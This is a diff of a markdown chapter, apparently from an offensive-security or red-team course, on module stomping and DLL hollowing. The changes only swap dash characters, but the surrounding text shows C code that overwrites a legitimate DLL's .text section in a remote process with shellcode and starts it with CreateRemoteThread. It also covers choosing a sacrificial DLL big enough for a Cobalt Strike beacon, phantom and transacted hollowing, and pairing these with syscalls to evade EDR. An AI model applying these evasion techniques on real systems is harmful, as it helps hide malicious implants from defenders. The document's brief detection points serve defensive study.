@@ -1,4 +1,4 @@
-# 13 — Module Stomping & DLL Hollowing
+# 13 - Module Stomping & DLL Hollowing
 
 ## The Problem Module Stomping Solves
 
@@ -6,12 +6,12 @@ Every injection technique in Chapter 12 allocates **new memory** to hold the she
 
 ```
 Memory scan finds:
-  0x1A0040000 — 0x1A0050000
+  0x1A0040000 - 0x1A0050000
     Type: Private          ← not backed by any DLL/EXE on disk
     Protection: Execute    ← executable
     Content: looks like code
 
-Verdict: SHELLCODE — unbacked executable memory
+Verdict: SHELLCODE - unbacked executable memory
 ```
 
 Module stomping eliminates this signal by placing shellcode into memory that **belongs to a legitimate DLL**, so it appears backed by a real file on disk.
@@ -35,7 +35,7 @@ After stomping:
     Protection: Execute + Read
 ```
 
-EDR sees code running from `mshtml.dll`'s memory — a legitimate Microsoft DLL.
+EDR sees code running from `mshtml.dll`'s memory - a legitimate Microsoft DLL.
 
 ## Implementation
 
@@ -148,7 +148,7 @@ void remote_module_stomp(HANDLE hProcess, unsigned char *shellcode, size_t sc_si
     VirtualProtectEx(hProcess, remote_text, text_sz, PAGE_EXECUTE_READ, &old);
 
     // 6. Execute via APC or remote thread
-    // Thread start address is inside mshtml.dll's memory — looks legitimate
+    // Thread start address is inside mshtml.dll's memory - looks legitimate
     CreateRemoteThread(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)remote_text,
                        NULL, 0, NULL);
 }
@@ -160,15 +160,15 @@ The DLL you stomp must meet specific criteria:
 
 ### Must-Have
 
-1. **Large enough .text section** — must fit your shellcode (Cobalt Strike beacon is ~300KB)
-2. **Not critical to the process** — stomping it shouldn't crash the host
-3. **Not integrity-checked** — some DLLs are verified at runtime
+1. **Large enough .text section** - must fit your shellcode (Cobalt Strike beacon is ~300KB)
+2. **Not critical to the process** - stomping it shouldn't crash the host
+3. **Not integrity-checked** - some DLLs are verified at runtime
 
 ### Nice-to-Have
 
-4. **Commonly loaded** — a DLL that many processes load won't stand out
-5. **Large export table** — more exports = more legitimate-looking
-6. **Not frequently called** — its functions won't be called after stomping (would crash)
+4. **Commonly loaded** - a DLL that many processes load won't stand out
+5. **Large export table** - more exports = more legitimate-looking
+6. **Not frequently called** - its functions won't be called after stomping (would crash)
 
 ### Common Choices
 
@@ -203,7 +203,7 @@ do {
 
     for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
         if (memcmp(sec[i].Name, ".text", 5) == 0 && sec[i].Misc.VirtualSize > 300000) {
-            printf("[+] %s — .text size: %d bytes\n", fd.cFileName, sec[i].Misc.VirtualSize);
+            printf("[+] %s - .text size: %d bytes\n", fd.cFileName, sec[i].Misc.VirtualSize);
         }
     }
     FreeLibrary(hMod);
@@ -216,7 +216,7 @@ A variation that loads a DLL from a **different path** than usual, making it har
 
 ```c
 // Instead of loading from System32, copy the DLL to a temp location
-// and load from there — the VAD entry shows a different path
+// and load from there - the VAD entry shows a different path
 
 CopyFile("C:\\Windows\\System32\\mshtml.dll", "C:\\Users\\Public\\mshtml.dll", FALSE);
 HMODULE hMod = LoadLibraryA("C:\\Users\\Public\\mshtml.dll");
@@ -229,7 +229,7 @@ DeleteFile("C:\\Users\\Public\\mshtml.dll");
 // DLL remains loaded even after file is deleted
 ```
 
-**Advanced variant — load from a non-existent path:**
+**Advanced variant - load from a non-existent path:**
 
 Use `NtCreateSection` with a transacted or deleted file to create a section that points to a file that doesn't exist on disk. The DLL appears loaded but the backing file can't be found for verification.
 
@@ -330,13 +330,13 @@ For maximum stealth, combine module stomping with direct/indirect syscalls:
 ## Key Takeaways
 
 1. Module stomping solves the "unbacked executable memory" detection by placing shellcode in legitimate DLL memory
-2. The `.text` section of a sacrificial DLL is overwritten with shellcode — EDR sees code running from a real DLL
+2. The `.text` section of a sacrificial DLL is overwritten with shellcode - EDR sees code running from a real DLL
 3. The sacrificial DLL must be large enough, non-critical, and preferably something commonly loaded
 4. Phantom DLL hollowing and TxF transacted hollowing add layers by manipulating the backing file
 5. Primary detection is memory integrity checking (comparing disk vs memory) and private page tracking
-6. `VirtualProtect` on DLL code sections is itself an IOC — combine with syscalls to avoid the hooked API
+6. `VirtualProtect` on DLL code sections is itself an IOC - combine with syscalls to avoid the hooked API
 7. Module stomping is most effective when combined with indirect syscalls and call stack spoofing
 
 ---
 
-[← Previous: 12 — Process Injection](12-process-injection.md) | [Next: 14 — Direct & Indirect Syscalls →](14-syscalls.md)
+[← Previous: 12 - Process Injection](12-process-injection.md) | [Next: 14 - Direct & Indirect Syscalls →](14-syscalls.md)
